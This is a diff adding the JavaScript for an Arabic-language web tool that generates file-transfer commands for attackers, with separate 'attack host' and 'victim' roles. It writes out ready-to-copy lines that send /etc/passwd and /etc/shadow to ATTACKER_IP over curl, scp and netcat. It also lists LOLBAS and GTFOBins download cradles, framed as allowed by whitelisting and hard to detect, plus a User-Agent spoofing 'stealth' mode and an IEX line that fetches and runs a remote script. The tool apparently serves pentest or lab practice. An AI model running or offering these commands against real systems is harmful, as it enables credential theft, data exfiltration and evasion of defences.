+          title: '⭐ curl Upload إلى uploadserver',
+          priority: 1, safety: 'high',
+          tags: ['HTTPS','موثوق'],
+          attacker: `# خطوة 1: اعمل self-signed certificate للـ HTTPS\n# -x509 = نوع الـ cert | -nodes = بدون encryption على الـ key\n# -subj '/CN=server' = بيتخطى الأسئلة التفاعلية\nopenssl req -x509 -out server.pem -keyout server.pem \\\n    -newkey rsa:2048 -nodes -sha256 -subj '/CN=server'\n\n# خطوة 2: شغّل الـ upload server في فولدر جديد\nmkdir https && cd https\nsudo python3 -m uploadserver 443 --server-certificate ~/server.pem`,
+          victim: `# -X POST = إرسال POST request (مش GET)\n# -F 'files=@PATH' = إرسال ملف كـ form data\n# ممكن تبعت ملفات كتير في نفس الأمر\n# --insecure = تجاهل الـ self-signed certificate\ncurl -X POST https://ATTACKER_IP/upload \\\n    -F 'files=@/etc/passwd' \\\n    -F 'files=@/etc/shadow' \\\n    --insecure`,
+          note: null
+        });
+        methods.push({
+          title: 'Python HTTP Server على الضحية (تحميل منها)',
+          priority: 2, safety: 'medium',
+          tags: ['الضحية هي السيرفر'],
+          attacker: `wget VICTIM_IP:8000/sensitive_file.txt`,
+          victim: `python3 -m http.server 8000\n# أو PHP:\nphp -S 0.0.0.0:8000\n# أو Ruby:\nruby -run -ehttpd . -p8000`,
+          note: 'بتشغل سيرفر على الضحية وتحمّل الملف من جهازك'
+        });
+      }
+      if (c.includes('ssh_allowed')) {
+        methods.push({
+          title: '⭐ SCP Upload',
+          priority: 1, safety: 'high',
+          tags: ['مشفر','الأآمن'],
+          attacker: `sudo systemctl start ssh`,
+          victim: `scp /etc/passwd USER@ATTACKER_IP:/home/USER/`,
+          note: null
+        });
+      }
+      if (!c.includes('no_nc')) {
+        methods.push({
+          title: 'Netcat Upload',
+          priority: 3, safety: 'medium',
+          tags: ['TCP مباشر'],
+          attacker: `nc -lvnp 443 > received_file`,
+          victim: `nc ATTACKER_IP 443 < /etc/passwd`,
+          note: null
+        });
+      }
+    }
+  }
+
+  if (methods.length === 0) {
+    methods.push({
+      title: '⚡ Base64 — الملاذ الأخير',
+      priority: 1, safety: 'high',
+      tags: ['يعمل دائماً','بدون شبكة'],
+      attacker: os === 'windows' ? `cat FILE | base64 -w 0; echo` : `cat FILE | base64 -w 0; echo`,
+      victim: os === 'windows'
+        ? `[IO.File]::WriteAllBytes("C:\\FILE", [Convert]::FromBase64String("BASE64"))`
+        : `echo 'BASE64' | base64 -d > FILE`,
+      note: 'الطريقة الوحيدة لما كل حاجة تاني مش شغالة'
+    });
+  }
+
+  methods.sort((a,b) => a.priority - b.priority);
+  renderResults(methods);
+}
+
+function generateCommands() {
+  const {os, dir} = state;
+  document.getElementById('assist-step3').style.display = 'none';
+  document.getElementById('assist-step-recon').style.display = 'block';
+  renderRecon(os, dir);
+}
+
+function renderResults(methods) {
+  const {os, dir, stealthMode, constraints} = state;
+  const osLabel = os === 'windows' ? '🪟 Windows' : '🐧 Linux';
+  const dirLabel = dir === 'download' ? '⬇️ تحميل للضحية' : '⬆️ رفع من الضحية';
+  const needEncrypt = constraints.includes('encrypt_needed');
+
+  let html = `
+    <div class="card">
+      <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:1rem;flex-wrap:wrap;gap:.5rem">
+        <div class="card-title" style="margin:0"><i class="ti ti-sparkles" style="color:var(--accent-yellow)"></i> الأوامر الموصى بها</div>
+        <div style="display:flex;gap:.5rem;flex-wrap:wrap">
+          <span class="badge badge-blue">${osLabel}</span>
+          <span class="badge badge-orange">${dirLabel}</span>
+          ${stealthMode ? `<span class="badge badge-purple"><i class="ti ti-ghost"></i> Stealth ON</span>` : ''}
+        </div>
+      </div>
+      ${needEncrypt ? `<div class="alert alert-danger" style="margin-bottom:1rem"><i class="ti ti-lock"></i> <span><strong>⚠️ OPSEC:</strong> الداتا حساسة — استخدم SCP أو HTTPS فقط، وفكّر في تشفير الملف قبل النقل بـ <code style="font-family:var(--font-mono)">openssl enc -aes256</code></span></div>` : ''}
+      <div class="alert alert-info" style="margin-bottom:1rem">
+        <i class="ti ti-info-circle"></i>
+        <span>مرتبة من الأفضل للأقل — القيم اتجابت من الـ IP وPort وFile اللي كتبتهم فوق</span>
+      </div>
+  `;
+
+  methods.forEach((m, i) => {
+    const safetyColor = m.safety === 'high' ? 'green' : m.safety === 'medium' ? 'yellow' : 'red';
+    const safetyLabel = m.safety === 'high' ? 'آمن' : m.safety === 'medium' ? 'متوسط' : 'محفوف بالمخاطر';
+
+    // Apply stealth to victim commands on Windows download
+    let attackerCmd = m.attacker || '';
+    let victimCmd = m.victim || '';
+    if (stealthMode && os === 'windows' && victimCmd.includes('Invoke-WebRequest')) {
+      victimCmd = victimCmd.replace(
+        /Invoke-WebRequest (http[^\s]+)/g,
+        `$UA=[Microsoft.PowerShell.Commands.PSUserAgent]::Chrome\nInvoke-WebRequest $1 -UserAgent $UA`
+      );
+    }
+
+    html += `
+      <div class="result-box" style="margin-bottom:1.5rem">
+        <div class="result-header">
+          <div style="display:flex;align-items:center;gap:.5rem;flex-wrap:wrap">
+            <span style="background:#161b22;border:1px solid var(--border);border-radius:50%;width:24px;height:24px;display:flex;align-items:center;justify-content:center;font-size:.8rem;color:var(--accent-blue)">${i+1}</span>
+            <span class="result-title">${m.title}</span>
+          </div>
+          <div style="display:flex;gap:.4rem;flex-wrap:wrap">
+            <span class="badge badge-${safetyColor}">${safetyLabel}</span>
+            ${m.tags.map(t => `<span class="badge badge-purple">${t}</span>`).join('')}
+          </div>
+        </div>
+    `;
+
+    if (attackerCmd) {
+      html += `
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-device-desktop"></i> على جهازك (Attack Host) — شغّل أولاً:</div>
+          <div class="cmd-code" data-raw="${escAttr(attackerCmd)}" style="position:relative">${escHtml(attackerCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(attackerCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+      `;
+    }
+
+    html += `
+      <div class="cmd-block">
+        <div class="cmd-label"><i class="ti ti-crosshair"></i> على جهاز الضحية:</div>
+        <div class="cmd-code" data-raw="${escAttr(victimCmd)}" style="position:relative">${escHtml(victimCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(victimCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+      </div>
+    `;
+
+    if (m.note) {
+      html += `<div class="info-box"><i class="ti ti-note"></i> <span>${m.note}</span></div>`;
+    }
+    if (stealthMode && os === 'windows' && victimCmd.includes('PSUserAgent')) {
+      html += `<div class="info-box" style="margin-top:.5rem"><i class="ti ti-ghost"></i> <span>Stealth: تم تغيير الـ User-Agent لـ Chrome تلقائياً</span></div>`;
+    }
+    html += `</div>`;
+  });
+
+  // ═══ OPSEC Encryption Block (إجباري عند الداتا الحساسة) ═══
+  if (needEncrypt) {
+    html += buildEncryptStep(os);
+  }
+
+  // ═══ LOLBins / GTFOBins Section (عند القيود) ═══
+  const needLol = os === 'windows'
+    ? (constraints.includes('av_active') || constraints.includes('no_ps') || constraints.includes('no_tools'))
+    : (constraints.includes('no_tools') || constraints.includes('no_http'));
+  if (needLol) {
+    html += buildLolSection(os);
+  }
+
+  html += `
+    <div class="warn-box">
+      <i class="ti ti-shield"></i>
+      <span><strong>تحقق دايماً من الـ Hash بعد النقل:</strong><br>
+      Linux: <code style="font-family:var(--font-mono)">md5sum FILE</code> &nbsp;|&nbsp; Windows: <code style="font-family:var(--font-mono)">Get-FileHash FILE -Algorithm MD5</code></span>
+    </div>
+    <div style="margin-top:1rem;display:flex;gap:.75rem;flex-wrap:wrap">
+      <button class="btn btn-secondary" onclick="resetAssist()"><i class="ti ti-refresh"></i> ابدأ من جديد</button>
+      <button class="btn btn-secondary" onclick="showSection('learn')"><i class="ti ti-book-2"></i> الوضع التعليمي</button>
+    </div>
+    </div>
+  `;
+
+  document.getElementById('results-container').innerHTML = html;
+  document.getElementById('assist-step3').style.display = 'none';
+  document.getElementById('assist-step4').style.display = 'block';
+  // Apply dynamic values immediately
+  applyDynamicToResults();
+}
+
+/* ═══════════════════════════════════════════════════════════
+   LOLBAS & GTFOBins Databases
+   تُستخدم عند: av_active أو no_tools أو no_ps
+   ═══════════════════════════════════════════════════════════ */
+const LOLBAS_DB = [
+  {
+    name: 'certutil.exe',
+    action: 'Download',
+    risk: '⚠️ مكتشف بـ AMSI',
+    cmd: 'certutil.exe -verifyctl -split -f http://ATTACKER_IP:8000/FILE\n# أو:\ncertutil.exe -urlcache -split -f http://ATTACKER_IP:8000/FILE FILE'
+  },
+  {
+    name: 'bitsadmin.exe',
+    action: 'Download',
+    risk: '🟡 مكتشف بـ UA',
+    cmd: 'bitsadmin /transfer job /priority foreground http://ATTACKER_IP:8000/FILE C:\\Temp\\FILE'
+  },
+  {
+    name: 'Start-BitsTransfer',
+    action: 'Download',
+    risk: '🟡 مكتشف بـ UA',
+    cmd: 'Import-Module bitstransfer\nStart-BitsTransfer -Source "http://ATTACKER_IP:8000/FILE" -Destination "C:\\Temp\\FILE"'
+  },
+  {
+    name: 'GfxDownloadWrapper.exe',
+    action: 'Download',
+    risk: '✅ أقل شهرة',
+    cmd: 'GfxDownloadWrapper.exe "http://ATTACKER_IP:8000/FILE" "C:\\Temp\\FILE"\n# ملاحظة: يتطلب Intel Graphics Driver مثبت على الجهاز'
+  },
+  {
+    name: 'CertReq.exe',
+    action: 'Upload',
+    risk: '✅ نادر الاستخدام',
+    cmd: 'certreq.exe -Post -config http://ATTACKER_IP:8000/ C:\\Windows\\win.ini\n# الرد يظهر في الـ server log على جهازك'
+  },
+  {
+    name: 'MpCmdRun.exe',
+    action: 'Download',
+    risk: '✅ موثوق جداً',
+    cmd: 'MpCmdRun.exe -DownloadFile -url http://ATTACKER_IP:8000/FILE -path C:\\Temp\\FILE\n# بيجي مع Windows Defender — موثوق بشكل كامل من الـ whitelist'
+  },
+  {
+    name: 'expand.exe',
+    action: 'Download (Local Copy)',
+    risk: '✅ بدون شبكة',
+    cmd: 'expand \\\\ATTACKER_IP\\share\\FILE C:\\Temp\\FILE\n# يحتاج SMB — ينسخ الملف من UNC path'
+  }
+];
+
+const GTFOBINS_DB = [
+  {
+    name: 'openssl',
+    action: 'Download (مشفر)',
+    risk: '✅ مشفر TLS',
+    cmd: '# على جهازك:\nopenssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out cert.pem\nopenssl s_server -quiet -accept 443 -cert cert.pem -key key.pem < FILE\n\n# على الضحية:\nopenssl s_client -connect ATTACKER_IP:443 -quiet > FILE'
+  },
+  {
+    name: 'python3',
+    action: 'Download',
+    risk: '✅ بدون wget/curl',
+    cmd: 'python3 -c \'import urllib.request;urllib.request.urlretrieve("http://ATTACKER_IP:8000/FILE","FILE")\''
+  },
+  {
+    name: 'php',
+    action: 'Download',
+    risk: '✅ بدون wget/curl',
+    cmd: "php -r '$f=file_get_contents(\"http://ATTACKER_IP:8000/FILE\");file_put_contents(\"FILE\",$f);'"
+  },
+  {
+    name: 'perl',
+    action: 'Download',
+    risk: '✅ بدون wget/curl',
+    cmd: "perl -e 'use LWP::Simple;getstore(\"http://ATTACKER_IP:8000/FILE\",\"FILE\");'"
+  },
+  {
+    name: 'ruby',
+    action: 'Download',
+    risk: '✅ بدون wget/curl',
+    cmd: "ruby -e 'require \"net/http\";File.write(\"FILE\",Net::HTTP.get(URI.parse(\"http://ATTACKER_IP:8000/FILE\")))'"
+  },
+  {
+    name: '/dev/tcp (Bash)',
+    action: 'Download',
+    risk: '✅ Bash built-in',
+    cmd: 'exec 3<>/dev/tcp/ATTACKER_IP/80\necho -e "GET /FILE HTTP/1.1\\n\\n">&3\ncat <&3 > FILE'
+  },
+  {
+    name: 'nc / ncat',
+    action: 'Download/Upload',
+    risk: '🟡 قد يُكتشف',
+    cmd: '# Download — جهازك يبعت:\nsudo ncat -l -p 443 --send-only < FILE\nnc ATTACKER_IP 443 > FILE\n\n# Upload — الضحية تبعت:\nnc ATTACKER_IP 443 < /etc/passwd'
+  }
+];
+
+/* ═══════════════════════════════════════════════════════════
+   buildLolSection: يبني قسم LOLBins/GTFOBins في نهاية النتائج
+   يُستدعى عند: av_active أو no_tools أو no_ps (Windows)
+                 no_tools أو no_http (Linux)
+   ═══════════════════════════════════════════════════════════ */
+function buildLolSection(os) {
+  const db = os === 'windows' ? LOLBAS_DB : GTFOBINS_DB;
+  const title = os === 'windows'
+    ? '<i class="ti ti-brand-windows" style="color:var(--accent-blue)"></i> LOLBAS — بدائل Living off the Land (Windows)'
+    : '<i class="ti ti-brand-ubuntu" style="color:var(--accent-yellow)"></i> GTFOBins — بدائل Living off the Land (Linux)';
+  const link = os === 'windows'
+    ? 'https://lolbas-project.github.io/'
+    : 'https://gtfobins.github.io/';
+  const linkLabel = os === 'windows' ? 'lolbas-project.github.io' : 'gtfobins.github.io';
+
+  let rows = db.map(tool => `
+    <div style="background:#040810;border:1px solid #21262d;border-radius:var(--radius);padding:.7rem .9rem;margin-bottom:.5rem;direction:ltr;text-align:left;position:relative">
+      <div style="display:flex;align-items:center;gap:.6rem;margin-bottom:.4rem;flex-wrap:wrap">
+        <span style="font-family:var(--font-mono);font-size:.82rem;font-weight:700;color:#ff9492">${escHtml(tool.name)}</span>
+        <span style="font-size:.72rem;background:#58a6ff12;border:1px solid #58a6ff30;border-radius:4px;padding:.1rem .4rem;color:#79c0ff">${escHtml(tool.action)}</span>
+        <span style="font-size:.72rem;color:var(--text-muted)">${tool.risk}</span>
+      </div>
+      <div style="font-family:var(--font-mono);font-size:.78rem;color:#7ee787;white-space:pre-wrap;word-break:break-all;position:relative">
+        ${escHtml(tool.cmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(tool.cmd)}')"><i class="ti ti-copy"></i> نسخ</button>
+      </div>
+    </div>
+  `).join('');
+
+  return `
+    <div class="result-box" style="margin-bottom:1.5rem;border-color:#bc8cff40">
+      <div class="result-header">
+        <span class="result-title" style="color:var(--accent-purple)">${title}</span>
+        <span class="badge badge-purple">Living off the Land</span>
+      </div>
+      <div class="alert alert-warn" style="margin-bottom:.85rem">
+        <i class="ti ti-shield-check"></i>
+        <span>هذه الأدوات <strong>موجودة أصلاً</strong> على الجهاز — مسموح بها في الـ Whitelisting وأصعب اكتشافاً من الأدوات الخارجية</span>
+      </div>
+      ${rows}
+      <div class="info-box" style="margin-top:.5rem">
+        <i class="ti ti-external-link"></i>
+        <span>مصدر شامل: <a href="${link}" target="_blank" style="color:var(--accent-blue)">${linkLabel}</a> — ابحث بـ "file download" أو "file upload"</span>
+      </div>
+    </div>
+  `;
+}
+
+/* ═══════════════════════════════════════════════════════════
+   buildEncryptStep: يبني بطاقة أكواد التشفير الكاملة
+   متصلة بالـ Dynamic Inputs (ATTACKER_IP / FILE)
+   يُستدعى عند: encrypt_needed = true
+   ═══════════════════════════════════════════════════════════ */
+function buildEncryptStep(os) {
+  const ip   = document.getElementById('dyn-ip').value.trim()   || 'ATTACKER_IP';
+  const file = document.getElementById('dyn-file').value.trim() || 'FILE';
+
+  if (os === 'windows') {
+    const loadScript = `IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/Invoke-AESEncryption.ps1')`;
+    const encryptCmd = `Invoke-AESEncryption -Mode Encrypt -Key "p4ssw0rd" -Path .\\${file}\n# الناتج: ${file}.aes — انقل هذا الملف المشفر بدلاً من الأصلي`;
+    const decryptCmd = `# على جهازك بعد الاستلام:\nInvoke-AESEncryption -Mode Decrypt -Key "p4ssw0rd" -Path .\\${file}.aes`;
+
+    return `
+      <div class="result-box" style="margin-bottom:1.5rem;border-color:#ff7b7260">
+        <div class="result-header">
+          <span class="result-title" style="color:var(--accent-red)"><i class="ti ti-lock"></i> 🔐 OPSEC إجباري — تشفير AES قبل النقل</span>
+          <span class="badge badge-red">Encrypt First!</span>
+        </div>
+        <div class="alert alert-danger" style="margin-bottom:.85rem">
+          <i class="ti ti-alert-triangle"></i>
+          <span>الداتا حساسة — <strong>لا تنقل الملف بدون تشفير!</strong> نفّذ الأوامر التالية أولاً على الضحية</span>
+        </div>
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-download"></i> الخطوة 1: حمّل سكريبت Invoke-AESEncryption</div>
+          <div class="cmd-code" data-raw="${escAttr(loadScript)}" style="position:relative">${escHtml(loadScript)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(loadScript)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-lock"></i> الخطوة 2: شفّر الملف (على الضحية)</div>
+          <div class="cmd-code" data-raw="${escAttr(encryptCmd)}" style="position:relative">${escHtml(encryptCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(encryptCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-lock-open"></i> الخطوة 3: فك التشفير بعد الاستلام</div>
+          <div class="cmd-code" data-raw="${escAttr(decryptCmd)}" style="position:relative">${escHtml(decryptCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(decryptCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+        <div class="warn-box">
+          <i class="ti ti-key"></i>
+          <span>غيّر كلمة المرور "p4ssw0rd" لكلمة مرور قوية وشاركها مع فريقك عبر قناة آمنة منفصلة — لا تُرسلها مع الملف!</span>
+        </div>
+      </div>
+    `;
+  } else {
+    // Linux — openssl enc -aes256
+    const encryptCmd = `openssl enc -aes256 -iter 100000 -pbkdf2 -in ${file} -out ${file}.enc\n# أدخل كلمة مرور قوية عند الطلب — الناتج: ${file}.enc`;
+    const decryptCmd = `# على جهازك بعد الاستلام:\nopenssl enc -d -aes256 -iter 100000 -pbkdf2 -in ${file}.enc -out ${file}`;
+
+    return `
+      <div class="result-box" style="margin-bottom:1.5rem;border-color:#ff7b7260">
+        <div class="result-header">
+          <span class="result-title" style="color:var(--accent-red)"><i class="ti ti-lock"></i> 🔐 OPSEC إجباري — تشفير OpenSSL AES-256 قبل النقل</span>
+          <span class="badge badge-red">Encrypt First!</span>
+        </div>
+        <div class="alert alert-danger" style="margin-bottom:.85rem">
+          <i class="ti ti-alert-triangle"></i>
+          <span>الداتا حساسة — <strong>لا تنقل الملف بدون تشفير!</strong> نفّذ الأوامر التالية أولاً على الضحية</span>
+        </div>
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-lock"></i> الخطوة 1: شفّر الملف (على الضحية)</div>
+          <div class="cmd-code" data-raw="${escAttr(encryptCmd)}" style="position:relative">${escHtml(encryptCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(encryptCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+        <div class="cmd-block">
+          <div class="cmd-label"><i class="ti ti-lock-open"></i> الخطوة 2: فك التشفير بعد الاستلام</div>
+          <div class="cmd-code" data-raw="${escAttr(decryptCmd)}" style="position:relative">${escHtml(decryptCmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(decryptCmd)}')"><i class="ti ti-copy"></i> نسخ</button></div>
+        </div>
+        <div class="warn-box">
+          <i class="ti ti-key"></i>
+          <span>انقل الملف المشفر <code style="font-family:var(--font-mono)">${escHtml(file)}.enc</code> بدلاً من الأصلي — وشارك كلمة المرور عبر قناة آمنة منفصلة</span>
+        </div>
+      </div>
+    `;
+  }
+}
+
+function escHtml(s) {
+  return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+}
+function escAttr(s) {
+  return s.replace(/'/g,'&#39;').replace(/\n/g,'\\n').replace(/\\/g,'\\\\');
+}
+
+function copyCmd(btn, text) {
+  const decoded = text.replace(/\\n/g,'\n').replace(/\\\\/g,'\\');
+  navigator.clipboard.writeText(decoded).then(() => {
+    btn.innerHTML = '<i class="ti ti-check"></i> تم!';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.innerHTML = '<i class="ti ti-copy"></i> نسخ'; btn.classList.remove('copied'); }, 2000);
+  });
+}
+</script>
+</body>
+</html>
